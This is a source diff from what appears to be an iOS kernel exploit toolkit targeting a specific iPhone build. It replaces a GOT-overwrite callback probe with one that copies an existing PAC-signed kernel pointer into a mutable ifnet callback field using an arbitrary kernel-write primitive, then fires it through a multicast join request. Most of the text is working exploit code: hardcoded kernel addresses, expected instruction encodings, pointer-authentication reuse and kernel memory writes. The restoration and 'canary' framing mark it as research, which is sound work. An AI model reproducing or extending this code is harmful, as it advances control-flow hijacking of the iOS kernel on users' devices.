@@ -910,49 +910,61 @@ enum {
 #define CND_BT_SELECTOR_VIRTUAL_MAX UINT64_C(0xfffffffffffffff8)
 
 /* Exact iPhone17,2 / 23A341 statics derived from the pinned kernelcache.
- * initIfnetParams loads the first address from the source GOT, signs it with
- * IA/0xe4fe, and stores it in the ifnet-init params.  The chosen canary is an
- * existing BTI-compatible `return ENOEXEC` entry; no executable memory is
- * created and no callback field is written. */
+ * dlil_resolve_multi loads if_check_multi from ifnet+0x2a8 and authenticates
+ * it with IA/0xe4fe and no address diversity. AppleIDAMInterface's packed
+ * kmod_info.start field carries an already-signed pointer under that exact
+ * context to a BTI-compatible two-argument wrapper. The wrapper returns zero
+ * when its private dispatch slot is idle. The probe reads both static slots,
+ * writes only the mutable heap callback field, and never mutates either slot. */
 static const uint64_t CNDPhysicalBluetoothSelectorStaticEtherCheckMulti =
     UINT64_C(0xfffffff00849044c);
-static const uint64_t CNDPhysicalBluetoothSelectorStaticCheckMultiGOT =
-    UINT64_C(0xfffffff0080b4020);
-static const uint64_t CNDPhysicalBluetoothSelectorStaticInitIfnetParams =
-    UINT64_C(0xfffffff00a6da548);
-static const uint64_t CNDPhysicalBluetoothSelectorStaticCheckMultiProducer =
-    UINT64_C(0xfffffff00a6da6f4);
-static const uint64_t CNDPhysicalBluetoothSelectorStaticENOEXECReturn =
-    UINT64_C(0xfffffff008a4b5d8);
+static const uint64_t CNDPhysicalBluetoothSelectorStaticCheckMultiConsumer =
+    UINT64_C(0xfffffff0084811d8);
+static const uint64_t CNDPhysicalBluetoothSelectorStaticKmodInfoStartSlot =
+    UINT64_C(0xfffffff00b44accc);
+static const uint64_t CNDPhysicalBluetoothSelectorStaticKmodStart =
+    UINT64_C(0xfffffff009551224);
+static const uint64_t CNDPhysicalBluetoothSelectorStaticKmodDispatchSlot =
+    UINT64_C(0xfffffff00b44ace0);
 static const uint32_t CNDPhysicalBluetoothSelectorExpectedBTIC =
     UINT32_C(0xd503245f);
-static const uint32_t CNDPhysicalBluetoothSelectorExpectedCheckMultiProducer[5] = {
-    UINT32_C(0xd0feced0), /* adrp x16, source GOT page */
-    UINT32_C(0xf9401210), /* ldr x16, [x16, #0x20] */
+static const uint32_t CNDPhysicalBluetoothSelectorExpectedCheckMultiConsumer[7] = {
+    UINT32_C(0xf9415689), /* ldr x9, [x20, #0x2a8] */
+    UINT32_C(0xb40000c9), /* cbz x9 */
+    UINT32_C(0x7100011f), /* cmp w8, #0 */
+    UINT32_C(0x9a9612a1), /* csel x1, x21, x22, ne */
+    UINT32_C(0xaa1403e0), /* mov x0, x20 */
     UINT32_C(0xd29c9fd1), /* mov x17, #0xe4fe */
-    UINT32_C(0xdac10230), /* pacia x16, x17 */
-    UINT32_C(0xf9002670), /* str x16, [x19, #0x48] */
+    UINT32_C(0xd73f0931), /* blraa x9, x17 */
 };
-static const uint32_t CNDPhysicalBluetoothSelectorExpectedENOEXEC[3] = {
+static const uint32_t CNDPhysicalBluetoothSelectorExpectedKmodStart[9] = {
     UINT32_C(0xd503245f), /* bti c */
-    UINT32_C(0x52800100), /* mov w0, #ENOEXEC */
+    UINT32_C(0xb000f7c8), /* adrp x8, dispatch-slot page */
+    UINT32_C(0x91338108), /* add x8, x8, #0xce0 */
+    UINT32_C(0xf9400110), /* ldr x16, [x8] */
+    UINT32_C(0xb4000070), /* cbz x16 */
+    UINT32_C(0xd29c9fd1), /* mov x17, #0xe4fe */
+    UINT32_C(0xd71f0a11), /* braa x16, x17 */
+    UINT32_C(0x52800000), /* mov w0, #0 */
     UINT32_C(0xd65f03c0), /* ret */
 };
 
 typedef struct {
-    uint64_t sourceAddress;
+    uint64_t callbackFieldAddress;
     uint64_t originalRaw;
     uint64_t originalTarget;
-    uint64_t chosenTarget;
-    uint8_t originalRegion[EARLY_KRW_LENGTH];
-    uint8_t armedRegion[EARLY_KRW_LENGTH];
+    uint64_t donorSlotAddress;
+    uint64_t donorRaw;
+    uint64_t donorTarget;
+    uint64_t dispatchSlotAddress;
+    uint64_t dispatchSlotOriginal;
     BOOL snapshotCaptured;
     BOOL writeAttempted;
     BOOL armed;
     BOOL immediateRestored;
     BOOL finalRestored;
     NSUInteger restoreAttempts;
-} CNDPhysicalBluetoothSelectorChosenCallbackCanary;
+} CNDPhysicalBluetoothSelectorSignedDonorCanary;
 
 /* Exact iPhone17,2 / 23A341 vtable address points. IOMachPort+0x20 is the
  * kernel-authenticated OSObject owned by an IOKit port. The IOService state
@@ -1144,184 +1156,246 @@ static BOOL CNDPhysicalBluetoothSelectorReadU64Checked(
         attemptCount, successCount);
 }
 
-static BOOL CNDPhysicalBluetoothSelectorPrepareChosenCallbackCanary(
-    CNDPhysicalBluetoothSelectorChosenCallbackCanary *canary,
+static BOOL CNDPhysicalBluetoothSelectorPrepareSignedDonorCanary(
+    CNDPhysicalBluetoothSelectorSignedDonorCanary *canary,
+    uint64_t expectedIfnet, uint64_t expectedOriginalRaw,
     NSMutableDictionary<NSString *, id> *report)
 {
-    if (canary == NULL || report == nil) return NO;
+    if (canary == NULL || report == nil ||
+        !CNDPhysicalBluetoothSelectorKernelObject(expectedIfnet)) return NO;
     memset(canary, 0, sizeof(*canary));
-    canary->sourceAddress =
-        CNDPhysicalBluetoothSelectorStaticCheckMultiGOT + g_kernel_slide;
-    canary->chosenTarget =
-        CNDPhysicalBluetoothSelectorStaticENOEXECReturn + g_kernel_slide;
+    canary->callbackFieldAddress = expectedIfnet +
+        CNDPhysicalBluetoothSelectorIfnetCheckMultiOffset;
+    canary->donorSlotAddress =
+        CNDPhysicalBluetoothSelectorStaticKmodInfoStartSlot + g_kernel_slide;
+    canary->donorTarget =
+        CNDPhysicalBluetoothSelectorStaticKmodStart + g_kernel_slide;
+    canary->dispatchSlotAddress =
+        CNDPhysicalBluetoothSelectorStaticKmodDispatchSlot + g_kernel_slide;
 
     NSUInteger attempts = 0;
     NSUInteger successes = 0;
-    uint32_t producer[
-        sizeof(CNDPhysicalBluetoothSelectorExpectedCheckMultiProducer) /
+    uint32_t consumer[
+        sizeof(CNDPhysicalBluetoothSelectorExpectedCheckMultiConsumer) /
             sizeof(uint32_t)] = {0};
-    uint32_t chosen[
-        sizeof(CNDPhysicalBluetoothSelectorExpectedENOEXEC) /
+    uint32_t donor[
+        sizeof(CNDPhysicalBluetoothSelectorExpectedKmodStart) /
             sizeof(uint32_t)] = {0};
-    BOOL sourceRead =
-        (canary->sourceAddress % EARLY_KRW_LENGTH) == 0 &&
-        CNDPhysicalBluetoothSelectorReadChecked(
-            canary->sourceAddress, canary->originalRegion,
-            sizeof(canary->originalRegion), &attempts, &successes);
-    BOOL producerRead = CNDPhysicalBluetoothSelectorReadChecked(
-        CNDPhysicalBluetoothSelectorStaticCheckMultiProducer + g_kernel_slide,
-        producer, sizeof(producer), &attempts, &successes);
-    BOOL chosenRead = CNDPhysicalBluetoothSelectorReadChecked(
-        canary->chosenTarget, chosen, sizeof(chosen), &attempts, &successes);
-    if (sourceRead) {
-        memcpy(&canary->originalRaw, canary->originalRegion,
-            sizeof(canary->originalRaw));
-        canary->originalTarget =
-            CNDPhysicalBluetoothSelectorStripInstructionPointer(
-                canary->originalRaw);
-        memcpy(canary->armedRegion, canary->originalRegion,
-            sizeof(canary->armedRegion));
-        memcpy(canary->armedRegion, &canary->chosenTarget,
-            sizeof(canary->chosenTarget));
-    }
+    BOOL callbackRead = CNDPhysicalBluetoothSelectorReadU64Checked(
+        canary->callbackFieldAddress, &canary->originalRaw,
+        &attempts, &successes);
+    BOOL donorSlotRead = CNDPhysicalBluetoothSelectorReadU64Checked(
+        canary->donorSlotAddress, &canary->donorRaw,
+        &attempts, &successes);
+    BOOL dispatchSlotRead = CNDPhysicalBluetoothSelectorReadU64Checked(
+        canary->dispatchSlotAddress, &canary->dispatchSlotOriginal,
+        &attempts, &successes);
+    BOOL consumerRead = CNDPhysicalBluetoothSelectorReadChecked(
+        CNDPhysicalBluetoothSelectorStaticCheckMultiConsumer + g_kernel_slide,
+        consumer, sizeof(consumer), &attempts, &successes);
+    BOOL donorRead = CNDPhysicalBluetoothSelectorReadChecked(
+        canary->donorTarget, donor, sizeof(donor), &attempts, &successes);
+    canary->originalTarget =
+        CNDPhysicalBluetoothSelectorStripInstructionPointer(
+            canary->originalRaw);
+    uint64_t donorStripped =
+        CNDPhysicalBluetoothSelectorStripInstructionPointer(
+            canary->donorRaw);
 
-    uint64_t expectedOriginal =
+    uint64_t expectedOriginalTarget =
         CNDPhysicalBluetoothSelectorStaticEtherCheckMulti + g_kernel_slide;
-    BOOL sourceExact = sourceRead &&
-        (canary->originalRaw == expectedOriginal ||
-            canary->originalTarget == expectedOriginal);
-    BOOL producerExact = producerRead && memcmp(
-        producer, CNDPhysicalBluetoothSelectorExpectedCheckMultiProducer,
-        sizeof(producer)) == 0;
-    BOOL chosenExact = chosenRead && memcmp(
-        chosen, CNDPhysicalBluetoothSelectorExpectedENOEXEC,
-        sizeof(chosen)) == 0;
-    canary->snapshotCaptured = sourceExact && producerExact && chosenExact;
+    BOOL callbackExact = callbackRead &&
+        canary->originalRaw == expectedOriginalRaw &&
+        canary->originalTarget == expectedOriginalTarget;
+    BOOL donorPointerExact = donorSlotRead &&
+        canary->donorRaw != 0 && canary->donorRaw != canary->donorTarget &&
+        donorStripped == canary->donorTarget;
+    BOOL dispatchSlotIdle = dispatchSlotRead &&
+        canary->dispatchSlotOriginal == 0;
+    BOOL consumerExact = consumerRead && memcmp(
+        consumer, CNDPhysicalBluetoothSelectorExpectedCheckMultiConsumer,
+        sizeof(consumer)) == 0;
+    BOOL donorInstructionsExact = donorRead && memcmp(
+        donor, CNDPhysicalBluetoothSelectorExpectedKmodStart,
+        sizeof(donor)) == 0;
+    canary->snapshotCaptured = callbackExact && donorPointerExact &&
+        dispatchSlotIdle && consumerExact && donorInstructionsExact;
 
-    report[@"callbackSourceAddress"] =
-        CNDPhysicalBluetoothBrokerHex(canary->sourceAddress);
-    report[@"callbackSourceRegionLength"] = @(sizeof(canary->originalRegion));
-    report[@"callbackSourceOriginalRegion"] = sourceRead
-        ? CNDPhysicalBluetoothSelectorDataHex([NSData dataWithBytes:
-            canary->originalRegion length:sizeof(canary->originalRegion)])
-        : @"";
-    report[@"callbackSourceArmedRegion"] = sourceRead
-        ? CNDPhysicalBluetoothSelectorDataHex([NSData dataWithBytes:
-            canary->armedRegion length:sizeof(canary->armedRegion)])
-        : @"";
-    report[@"callbackSourceOriginalRaw"] =
+    report[@"callbackDonorStrategy"] =
+        @"copy-existing-signed-kmod-info-start-into-mutable-ifnet-field";
+    report[@"callbackDonorPACKey"] = @"IA";
+    report[@"callbackDonorPACDiscriminator"] = @"0xe4fe";
+    report[@"callbackDonorAddressDiversity"] = @NO;
+    report[@"callbackDonorStaticDerivation"] =
+        @"chained-fixup IA/0xe4fe/no-address-diversity; consumer blraa IA/0xe4fe";
+    report[@"callbackDonorSlotAddress"] =
+        CNDPhysicalBluetoothBrokerHex(canary->donorSlotAddress);
+    report[@"callbackDonorRaw"] =
+        CNDPhysicalBluetoothBrokerHex(canary->donorRaw);
+    report[@"callbackDonorTarget"] =
+        CNDPhysicalBluetoothBrokerHex(canary->donorTarget);
+    report[@"callbackDonorTargetStripped"] =
+        CNDPhysicalBluetoothBrokerHex(donorStripped);
+    report[@"callbackDonorPointerLooksPACEncoded"] = @(
+        canary->donorRaw != 0 && canary->donorRaw != donorStripped);
+    report[@"callbackDonorPointerExact"] = @(donorPointerExact);
+    report[@"callbackDonorInstructionsRead"] = @(donorRead);
+    report[@"callbackDonorInstructionsExact"] = @(
+        donorInstructionsExact);
+    report[@"callbackDonorDispatchSlotAddress"] =
+        CNDPhysicalBluetoothBrokerHex(canary->dispatchSlotAddress);
+    report[@"callbackDonorDispatchSlotOriginal"] =
+        CNDPhysicalBluetoothBrokerHex(canary->dispatchSlotOriginal);
+    report[@"callbackDonorDispatchSlotRead"] = @(dispatchSlotRead);
+    report[@"callbackDonorDispatchSlotIdle"] = @(dispatchSlotIdle);
+    report[@"callbackConsumerAddress"] = CNDPhysicalBluetoothBrokerHex(
+        CNDPhysicalBluetoothSelectorStaticCheckMultiConsumer +
+            g_kernel_slide);
+    report[@"callbackConsumerInstructionsRead"] = @(consumerRead);
+    report[@"callbackConsumerInstructionsExact"] = @(consumerExact);
+    report[@"callbackFieldAddress"] =
+        CNDPhysicalBluetoothBrokerHex(canary->callbackFieldAddress);
+    report[@"callbackFieldOriginalRaw"] =
         CNDPhysicalBluetoothBrokerHex(canary->originalRaw);
-    report[@"callbackSourceOriginalTarget"] =
+    report[@"callbackFieldOriginalTarget"] =
         CNDPhysicalBluetoothBrokerHex(canary->originalTarget);
-    report[@"callbackSourceExpectedStockTarget"] =
-        CNDPhysicalBluetoothBrokerHex(expectedOriginal);
-    report[@"callbackSourceChosenTarget"] =
-        CNDPhysicalBluetoothBrokerHex(canary->chosenTarget);
-    report[@"callbackSourceChosenKind"] = @"existing-bti-return-enoexec";
-    report[@"callbackSourceInitIfnetParams"] =
-        CNDPhysicalBluetoothBrokerHex(
-            CNDPhysicalBluetoothSelectorStaticInitIfnetParams +
-                g_kernel_slide);
-    report[@"callbackSourceProducerAddress"] =
-        CNDPhysicalBluetoothBrokerHex(
-            CNDPhysicalBluetoothSelectorStaticCheckMultiProducer +
-                g_kernel_slide);
-    report[@"callbackSourceProducerDiscriminator"] = @"0xe4fe";
-    report[@"callbackSourceProducerRead"] = @(producerRead);
-    report[@"callbackSourceProducerExact"] = @(producerExact);
-    report[@"callbackSourceChosenInstructionsRead"] = @(chosenRead);
-    report[@"callbackSourceChosenInstructionsExact"] = @(chosenExact);
-    report[@"callbackSourceOriginalExact"] = @(sourceExact);
-    report[@"callbackSourceSnapshotCaptured"] = @(
+    report[@"callbackFieldExpectedStockTarget"] =
+        CNDPhysicalBluetoothBrokerHex(expectedOriginalTarget);
+    report[@"callbackFieldOriginalExact"] = @(callbackExact);
+    report[@"callbackDonorSnapshotCaptured"] = @(
         canary->snapshotCaptured);
-    report[@"callbackSourcePreflightReadAttempts"] = @(attempts);
-    report[@"callbackSourcePreflightReadSuccesses"] = @(successes);
+    report[@"callbackDonorPreflightReadAttempts"] = @(attempts);
+    report[@"callbackDonorPreflightReadSuccesses"] = @(successes);
     return canary->snapshotCaptured;
 }
 
-static BOOL CNDPhysicalBluetoothSelectorArmChosenCallbackCanary(
-    CNDPhysicalBluetoothSelectorChosenCallbackCanary *canary,
+static BOOL CNDPhysicalBluetoothSelectorReadDonorGuards(
+    CNDPhysicalBluetoothSelectorSignedDonorCanary *canary,
+    NSString *phase, NSMutableDictionary<NSString *, id> *report)
+{
+    if (canary == NULL || report == nil || phase.length == 0) return NO;
+    uint64_t donorRaw = 0;
+    uint64_t dispatchRaw = UINT64_MAX;
+    NSUInteger attempts = 0;
+    NSUInteger successes = 0;
+    BOOL donorRead = CNDPhysicalBluetoothSelectorReadU64Checked(
+        canary->donorSlotAddress, &donorRaw, &attempts, &successes);
+    BOOL dispatchRead = CNDPhysicalBluetoothSelectorReadU64Checked(
+        canary->dispatchSlotAddress, &dispatchRaw, &attempts, &successes);
+    BOOL stable = donorRead && dispatchRead &&
+        donorRaw == canary->donorRaw && dispatchRaw == 0;
+    NSString *prefix = [@"callbackDonor" stringByAppendingString:phase];
+    report[[prefix stringByAppendingString:@"SlotRaw"]] =
+        CNDPhysicalBluetoothBrokerHex(donorRaw);
+    report[[prefix stringByAppendingString:@"DispatchSlotRaw"]] =
+        CNDPhysicalBluetoothBrokerHex(dispatchRaw);
+    report[[prefix stringByAppendingString:@"GuardsStable"]] = @(stable);
+    report[[prefix stringByAppendingString:@"ReadAttempts"]] = @(attempts);
+    report[[prefix stringByAppendingString:@"ReadSuccesses"]] = @(successes);
+    return stable;
+}
+
+static BOOL CNDPhysicalBluetoothSelectorArmSignedDonorCanary(
+    CNDPhysicalBluetoothSelectorSignedDonorCanary *canary,
     NSMutableDictionary<NSString *, id> *report)
 {
     if (canary == NULL || report == nil || !canary->snapshotCaptured ||
         canary->writeAttempted) return NO;
-    canary->writeAttempted = YES;
-    report[@"gotMutationAttempted"] = @YES;
-    report[@"callbackSourceMutationAttempted"] = @YES;
-    report[@"callbackSourceMutationAPI"] =
-        @"kexploit_early_kwrite32bytes_checked";
-    BOOL writeAccepted = kexploit_early_kwrite32bytes_checked(
-        canary->sourceAddress, canary->armedRegion);
-    uint8_t observed[EARLY_KRW_LENGTH] = {0};
+    uint64_t before = 0;
     NSUInteger attempts = 0;
     NSUInteger successes = 0;
-    BOOL readback = CNDPhysicalBluetoothSelectorReadChecked(
-        canary->sourceAddress, observed, sizeof(observed),
-        &attempts, &successes);
-    BOOL exact = readback && memcmp(
-        observed, canary->armedRegion, sizeof(observed)) == 0;
-    canary->armed = writeAccepted && exact;
-    report[@"callbackSourceMutationWriteAccepted"] = @(writeAccepted);
-    report[@"callbackSourceMutationReadback"] = @(readback);
-    report[@"callbackSourceMutationReadbackExact"] = @(exact);
-    report[@"callbackSourceMutationReadbackRegion"] = readback
-        ? CNDPhysicalBluetoothSelectorDataHex([NSData dataWithBytes:observed
-            length:sizeof(observed)]) : @"";
-    report[@"callbackSourceMutationArmed"] = @(canary->armed);
+    BOOL beforeRead = CNDPhysicalBluetoothSelectorReadU64Checked(
+        canary->callbackFieldAddress, &before, &attempts, &successes);
+    BOOL beforeExact = beforeRead && before == canary->originalRaw;
+    BOOL guardsStable = beforeExact &&
+        CNDPhysicalBluetoothSelectorReadDonorGuards(
+            canary, @"BeforeArm", report);
+    canary->writeAttempted = beforeExact && guardsStable;
+    report[@"callbackFieldMutationAttempted"] = @(
+        canary->writeAttempted);
+    report[@"callbackFieldMutationAPI"] =
+        @"kexploit_early_kwrite64_checked";
+    report[@"callbackFieldBeforeArmRead"] = @(beforeRead);
+    report[@"callbackFieldBeforeArmRaw"] =
+        CNDPhysicalBluetoothBrokerHex(before);
+    report[@"callbackFieldBeforeArmExact"] = @(beforeExact);
+    BOOL writeAccepted = canary->writeAttempted &&
+        kexploit_early_kwrite64_checked(
+            canary->callbackFieldAddress, canary->donorRaw);
+    uint64_t observed = 0;
+    BOOL readback = CNDPhysicalBluetoothSelectorReadU64Checked(
+        canary->callbackFieldAddress, &observed, &attempts, &successes);
+    BOOL exact = readback && observed == canary->donorRaw;
+    BOOL guardsStableAfter = writeAccepted && exact &&
+        CNDPhysicalBluetoothSelectorReadDonorGuards(
+            canary, @"AfterArm", report);
+    canary->armed = writeAccepted && exact && guardsStableAfter;
+    report[@"callbackFieldMutationWriteAccepted"] = @(writeAccepted);
+    report[@"callbackFieldMutationReadback"] = @(readback);
+    report[@"callbackFieldMutationReadbackRaw"] =
+        CNDPhysicalBluetoothBrokerHex(observed);
+    report[@"callbackFieldMutationReadbackExact"] = @(exact);
+    report[@"callbackFieldMutationArmed"] = @(canary->armed);
+    report[@"callbackFieldMutationReadAttempts"] = @(attempts);
+    report[@"callbackFieldMutationReadSuccesses"] = @(successes);
     return canary->armed;
 }
 
-static BOOL CNDPhysicalBluetoothSelectorRestoreChosenCallbackCanary(
-    CNDPhysicalBluetoothSelectorChosenCallbackCanary *canary,
+static BOOL CNDPhysicalBluetoothSelectorRestoreSignedDonorCanary(
+    CNDPhysicalBluetoothSelectorSignedDonorCanary *canary,
     NSString *phase, NSMutableDictionary<NSString *, id> *report)
 {
     if (canary == NULL || report == nil || !canary->snapshotCaptured ||
         phase.length == 0) return NO;
-    NSString *prefix = [@"callbackSource" stringByAppendingString:phase];
-    uint8_t observed[EARLY_KRW_LENGTH] = {0};
+    NSString *prefix = [@"callbackField" stringByAppendingString:phase];
+    uint64_t observed = 0;
     NSUInteger readAttempts = 0;
     NSUInteger readSuccesses = 0;
-    BOOL read = CNDPhysicalBluetoothSelectorReadChecked(
-        canary->sourceAddress, observed, sizeof(observed),
+    BOOL read = CNDPhysicalBluetoothSelectorReadU64Checked(
+        canary->callbackFieldAddress, &observed,
         &readAttempts, &readSuccesses);
-    BOOL exact = read && memcmp(
-        observed, canary->originalRegion, sizeof(observed)) == 0;
+    BOOL exact = read && observed == canary->originalRaw;
     BOOL writeAcceptedEveryAttempt = YES;
     NSUInteger phaseRestoreAttempts = 0;
     for (NSUInteger attempt = 0; !exact && attempt < 3; attempt++) {
         phaseRestoreAttempts++;
         canary->restoreAttempts++;
-        BOOL writeAccepted = kexploit_early_kwrite32bytes_checked(
-            canary->sourceAddress, canary->originalRegion);
+        BOOL writeAccepted = kexploit_early_kwrite64_checked(
+            canary->callbackFieldAddress, canary->originalRaw);
         writeAcceptedEveryAttempt &= writeAccepted;
-        memset(observed, 0, sizeof(observed));
-        read = CNDPhysicalBluetoothSelectorReadChecked(
-            canary->sourceAddress, observed, sizeof(observed),
+        observed = 0;
+        read = CNDPhysicalBluetoothSelectorReadU64Checked(
+            canary->callbackFieldAddress, &observed,
             &readAttempts, &readSuccesses);
-        exact = read && memcmp(
-            observed, canary->originalRegion, sizeof(observed)) == 0;
+        exact = read && observed == canary->originalRaw;
     }
+    BOOL guardsStable = exact &&
+        CNDPhysicalBluetoothSelectorReadDonorGuards(
+            canary, phase, report);
+    BOOL restored = exact && guardsStable;
     report[[prefix stringByAppendingString:@"RestoreAttempts"]] = @(
         phaseRestoreAttempts);
     report[[prefix stringByAppendingString:@"RestoreWritesAccepted"]] = @(
         writeAcceptedEveryAttempt);
     report[[prefix stringByAppendingString:@"Readback"]] = @(read);
+    report[[prefix stringByAppendingString:@"ReadbackRaw"]] =
+        CNDPhysicalBluetoothBrokerHex(observed);
     report[[prefix stringByAppendingString:@"ReadbackExact"]] = @(exact);
-    report[[prefix stringByAppendingString:@"ReadbackRegion"]] = read
-        ? CNDPhysicalBluetoothSelectorDataHex([NSData dataWithBytes:observed
-            length:sizeof(observed)]) : @"";
+    report[[prefix stringByAppendingString:@"GuardsStable"]] = @(
+        guardsStable);
+    report[[prefix stringByAppendingString:@"Restored"]] = @(restored);
     report[[prefix stringByAppendingString:@"ReadAttempts"]] = @(
         readAttempts);
     report[[prefix stringByAppendingString:@"ReadSuccesses"]] = @(
         readSuccesses);
     if ([phase isEqualToString:@"Immediate"]) {
-        canary->immediateRestored = exact;
+        canary->immediateRestored = restored;
     } else if ([phase isEqualToString:@"Final"]) {
-        canary->finalRestored = exact;
+        canary->finalRestored = restored;
     }
-    report[@"callbackSourceTotalRestoreAttempts"] = @(
+    report[@"callbackFieldTotalRestoreAttempts"] = @(
         canary->restoreAttempts);
-    return exact;
+    return restored;
 }
 
 static uint64_t CNDPhysicalBluetoothSelectorDecodeSMRPointer(uint64_t raw)
@@ -3515,6 +3589,412 @@ static BOOL CNDPhysicalBluetoothSelectorConsumeChosenCallback(
 #endif
 }
 
+static BOOL CNDPhysicalBluetoothSelectorConsumeSignedDonorCallback(
+    uint64_t remoteScratch, uint64_t expectedRegistryID,
+    NSString *expectedBSDName, uint32_t nonce, pid_t callerPID,
+    uint64_t targetTask, mach_port_name_t targetConnection,
+    uint64_t expectedInterfaceObject, uint64_t expectedIfnet,
+    CNDPhysicalBluetoothSelectorSignedDonorCanary *canary,
+    NSMutableArray<NSDictionary<NSString *, id> *> *lifecycleTimeline,
+    NSMutableDictionary<NSString *, id> *report)
+{
+#define CND_SCHEMA12_SET(_key, _value) report[@_key] = (_value)
+    _Static_assert(
+        CND_BT_SELECTOR_INDEX_MULTICAST_REQUEST_OFFSET +
+                sizeof(struct group_req) <= CND_BT_SELECTOR_PAYLOAD_OFFSET,
+        "schema-12 request must not overlap serialized properties");
+
+    CND_SCHEMA12_SET("callbackConsumptionAttempted", @YES);
+    CND_SCHEMA12_SET("callbackConsumptionRunsInsideTarget", @YES);
+    CND_SCHEMA12_SET("callbackConsumptionTargetProcess",
+        @CND_BT_BROKER_PROCESS);
+    CND_SCHEMA12_SET("callbackConsumptionCallbackFieldWriteAttempted", @NO);
+    CND_SCHEMA12_SET("callbackConsumptionKernelWriteAttempted", @NO);
+    CND_SCHEMA12_SET("callbackConsumptionGlobalFieldWriteAttempted", @NO);
+    CND_SCHEMA12_SET("callbackConsumptionProtectedStaticWriteAttempted", @NO);
+    CND_SCHEMA12_SET("callbackConsumptionNameBasedIoctlAttempted", @NO);
+    CND_SCHEMA12_SET("callbackConsumptionIndexNativeStrategy",
+        @"AF_INET MCAST_JOIN_GROUP selects ifindex2ifnet directly");
+    CND_SCHEMA12_SET("callbackConsumptionStaticPath",
+        @"inp_join_group -> in_getmulti -> if_addmulti -> dlil_resolve_multi -> if_check_multi");
+    CND_SCHEMA12_SET("callbackConsumptionClaimBoundary",
+        @"One identical valid AF_INET group_req on one exact ifindex returns EAFNOSUPPORT with the stock signed callback, succeeds only while the mutable ifnet callback field contains an existing IA/0xe4fe/no-address-diversity signed donor, and returns EAFNOSUPPORT again after exact restoration. This is one fixed-ABI chosen-existing-PC canary, not chosen registers, general kcall, RX admission, or a PAC oracle.");
+    CND_SCHEMA12_SET("callbackConsumptionExpectedBaselineErrno",
+        @(EAFNOSUPPORT));
+    CND_SCHEMA12_SET("callbackConsumptionExpectedBaselineErrnoName",
+        @"EAFNOSUPPORT");
+    CND_SCHEMA12_SET("callbackConsumptionExpectedArmedResult", @0);
+    CND_SCHEMA12_SET("callbackConsumptionExpectedAbsentErrno",
+        @(EADDRNOTAVAIL));
+    CND_SCHEMA12_SET("callbackConsumptionExpectedAbsentErrnoName",
+        @"EADDRNOTAVAIL");
+
+    NSString *beforeIfnet = report[
+        @"createdInterfaceObservationBackingIfnet"];
+    NSString *beforeField = report[
+        @"createdInterfaceObservationCheckMultiField"];
+    NSString *beforeRaw = report[
+        @"createdInterfaceObservationCheckMultiRaw"];
+    NSString *beforeTarget = report[
+        @"createdInterfaceObservationCheckMultiTarget"];
+    NSString *expectedField = canary
+        ? CNDPhysicalBluetoothBrokerHex(canary->callbackFieldAddress) : @"";
+    NSString *expectedRaw = canary
+        ? CNDPhysicalBluetoothBrokerHex(canary->originalRaw) : @"";
+    NSString *expectedTarget = CNDPhysicalBluetoothBrokerHex(
+        CNDPhysicalBluetoothSelectorStaticEtherCheckMulti + g_kernel_slide);
+    BOOL beforeObservationExact = canary && canary->snapshotCaptured &&
+        [report[@"createdInterfaceStockCheckMultiObserved"] boolValue] &&
+        [beforeIfnet isEqualToString:
+            CNDPhysicalBluetoothBrokerHex(expectedIfnet)] &&
+        [beforeField isEqualToString:expectedField] &&
+        [beforeRaw isEqualToString:expectedRaw] &&
+        [beforeTarget isEqualToString:expectedTarget];
+    CND_SCHEMA12_SET("callbackConsumptionBeforeObservationExact",
+        @(beforeObservationExact));
+    CND_SCHEMA12_SET("callbackConsumptionBeforeIfnet", beforeIfnet ?: @"");
+    CND_SCHEMA12_SET("callbackConsumptionBeforeCheckMultiField",
+        beforeField ?: @"");
+    CND_SCHEMA12_SET("callbackConsumptionBeforeCheckMultiRaw",
+        beforeRaw ?: @"");
+    CND_SCHEMA12_SET("callbackConsumptionBeforeCheckMultiTarget",
+        beforeTarget ?: @"");
+
+    NSDictionary<NSString *, id> *lookupBefore =
+        CNDPhysicalBluetoothSelectorCaptureIfnetLookupJoin(
+            @"before-signed-donor-trigger", expectedIfnet,
+            expectedBSDName);
+    CND_SCHEMA12_SET("callbackConsumptionIfnetLookupJoinBefore",
+        lookupBefore);
+    BOOL lookupBeforeExact = [lookupBefore[@"lookupJoinExact"] boolValue];
+    BOOL parserAmbiguous =
+        [lookupBefore[@"ifunitParserAmbiguous"] boolValue];
+    BOOL nameBasedAddressable =
+        [lookupBefore[@"nameBasedIfreqAddressable"] boolValue];
+    BOOL multicastFlagBefore =
+        [lookupBefore[@"ifFlagsMulticast"] boolValue];
+    BOOL pfInetBucketEmptyBefore =
+        [lookupBefore[@"pfInetProtocolBucketEmpty"] boolValue];
+    uint16_t ifnetIndex =
+        (uint16_t)[lookupBefore[@"ifIndex"] unsignedIntValue];
+    BOOL indexIdentityExact = lookupBeforeExact && parserAmbiguous &&
+        !nameBasedAddressable && multicastFlagBefore &&
+        pfInetBucketEmptyBefore && ifnetIndex != 0;
+    CND_SCHEMA12_SET("callbackConsumptionIfunitParserAmbiguous",
+        @(parserAmbiguous));
+    CND_SCHEMA12_SET("callbackConsumptionNameBasedIfreqAddressable",
+        @(nameBasedAddressable));
+    CND_SCHEMA12_SET("callbackConsumptionIfIndex", @(ifnetIndex));
+    CND_SCHEMA12_SET("callbackConsumptionMulticastFlagBefore",
+        @(multicastFlagBefore));
+    CND_SCHEMA12_SET("callbackConsumptionPFInetBucketEmptyBefore",
+        @(pfInetBucketEmptyBefore));
+    CND_SCHEMA12_SET("callbackConsumptionIndexIdentityExact",
+        @(indexIdentityExact));
+    if (lifecycleTimeline != nil) {
+        [lifecycleTimeline addObject:
+            CNDPhysicalBluetoothSelectorCaptureLifecycleSample(
+                @"pre-signed-donor-trigger", targetTask,
+                targetConnection, expectedInterfaceObject)];
+    }
+
+    struct group_req request = {0};
+    request.gr_interface = ifnetIndex;
+    struct sockaddr_in *group =
+        (struct sockaddr_in *)(void *)&request.gr_group;
+    group->sin_len = sizeof(*group);
+    group->sin_family = AF_INET;
+    uint32_t multicastHostAddress = UINT32_C(0xeffe0000) |
+        (nonce & UINT32_C(0x0000ffff));
+    group->sin_addr.s_addr = htonl(multicastHostAddress);
+    uint64_t requestAddress = remoteScratch +
+        CND_BT_SELECTOR_INDEX_MULTICAST_REQUEST_OFFSET;
+    BOOL requestShapeExact = remoteScratch != 0 &&
+        remoteScratch != UINT64_MAX && expectedRegistryID != 0 &&
+        IN_MULTICAST(multicastHostAddress);
+    CND_SCHEMA12_SET("callbackConsumptionRequestAddress",
+        CNDPhysicalBluetoothBrokerHex(requestAddress));
